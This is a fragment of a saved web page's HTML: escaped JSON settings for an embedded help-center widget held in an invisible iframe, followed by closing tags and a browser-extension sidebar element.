issue&quot;},&quot;communitySettings&quot;:{&quot;enableCommunitySearch&quot;:false,&quot;selectedCommunityCategoryIds&quot;:&quot;&quot;,&quot;selectedCommunityProductAreaIds&quot;:&quot;&quot;,&quot;backgroundColor&quot;:&quot;&quot;,&quot;iconUrl&quot;:&quot;&quot;,&quot;textTitle&quot;:&quot;&quot;,&quot;textSubtitle&quot;:&quot;&quot;,&quot;titleColor&quot;:&quot;&quot;,&quot;subtitleColor&quot;:&quot;&quot;},&quot;invalidate&quot;:false,&quot;p&quot;:&quot;AP-H6XRJYUGEBGP-2&quot;,&quot;showIcon&quot;:true,&quot;isEmbedded&quot;:false,&quot;kcPositionType&quot;:&quot;absolute&quot;,&quot;enableKcSecureArticle&quot;:false},&quot;enableKcSecureArticle&quot;:false,&quot;disableLogs&quot;:false}" style="opacity: 0; transform: scale(0); visibility: hidden; position: absolute; top: -9999px; left: -9999px;"></iframe></body><chatgpt-sidebar data-gpts-theme="light"></chatgpt-sidebar></html>
